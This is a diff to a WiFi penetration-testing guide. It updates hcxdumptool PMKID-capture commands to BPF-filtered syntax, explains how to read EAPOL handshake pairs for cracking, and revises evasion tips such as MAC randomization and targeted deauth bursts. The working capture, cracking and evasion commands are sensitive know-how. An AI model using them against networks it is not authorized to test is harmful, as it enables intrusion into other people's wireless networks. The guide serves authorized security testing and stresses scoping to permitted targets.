@@ -40,11 +40,11 @@ sudo airmon-ng check kill && sudo airmon-ng start wlan0
 sudo iw reg set US
 
 # hcxdumptool is ACTIVE and attacks every AP and client it hears unless filtered.
-# The flags below are pre-6.3; 6.3+ uses -w and --bpf=<filter> (see offensive-wifi).
-# If a filter flag errors, fix the filter: never drop it. Scope to in-scope BSSIDs only.
-sudo hcxdumptool -i wlan0mon -o pmkid.pcapng \
-  --enable_status=1 \
-  --filterlist_ap=targets.txt --filtermode=2
+# hcxdumptool 6.3+ (2023) removed -o/--filterlist_ap/--filtermode: filter with a BPF program.
+# If a filter errors, fix the filter: never drop it. Scope to in-scope BSSIDs only.
+# Run on a managed (not monitor) interface; hcxdumptool sets monitor mode itself.
+sudo tcpdump -s 65535 -y IEEE802_11_RADIO wlan addr3 <AP_BSSID> or wlan addr2 <AP_BSSID> -ddd > scope.bpf
+sudo hcxdumptool -i wlan0 -w pmkid.pcapng --bpf=scope.bpf
 
 # Convert to hashcat format
 hcxpcapngtool -o hash.hc22000 pmkid.pcapng
@@ -76,10 +76,10 @@ The handshake will appear in airodump's top-right corner as `WPA handshake: AA:B
 
 ```bash
 hcxpcapngtool -o hash.hc22000 handshake-01.cap
-# Look for "M1+M2 ... AUTHORIZED" or "M2 ... AUTHORIZED" lines
+# Read the summary: counts of PMKIDs and EAPOL message pairs written
 ```
 
-If the tool reports the M1/M2 pair without proper EAPOL authentication, capture again. Bad / partial handshakes will fail to crack.
+hcxpcapngtool reports which EAPOL message pairs it wrote. M1+M2 pairs ("challenge") are crackable, but the client may have typed a wrong password; M2+M3 or M3+M4 pairs ("authorized") prove the client knew the PSK. If you only have challenge pairs and cracking fails, capture an authorized pair before concluding.
 
 ## Cracking
 
@@ -150,7 +150,7 @@ When OKC is enabled (common in WPA2-Enterprise too), the AP caches the PMK from 
 | PMKID flood (hcxdumptool default sends many association requests) | WIDS rule: rapid associations from a single MAC |
 | Monitor-mode interface | Some enterprise WIDS deployments fingerprint adjacent monitor radios |
 
-To minimize: PMKID with `--filtermode=2` (only target your authorized list), single targeted deauth bursts, randomize source MAC between captures.
+To minimize: PMKID capture with a `--bpf` scope filter (only your authorized BSSIDs), single targeted deauth bursts, randomize source MAC between captures.
 
 ## Engagement Cheatsheet
 
@@ -160,9 +160,8 @@ sudo airmon-ng check kill && sudo airmon-ng start wlan0
 sudo iw reg set US
 
 # 2. PMKID sweep first
-echo "AA:BB:CC:DD:EE:FF" > targets.txt
-sudo hcxdumptool -i wlan0mon -o pmkid.pcapng \
-  --enable_status=1 --filterlist_ap=targets.txt --filtermode=2
+sudo tcpdump -s 65535 -y IEEE802_11_RADIO wlan addr3 AA:BB:CC:DD:EE:FF or wlan addr2 AA:BB:CC:DD:EE:FF -ddd > scope.bpf
+sudo hcxdumptool -i wlan0 -w pmkid.pcapng --bpf=scope.bpf
 
 # 3. Convert + try crack
 hcxpcapngtool -o hash.hc22000 pmkid.pcapng
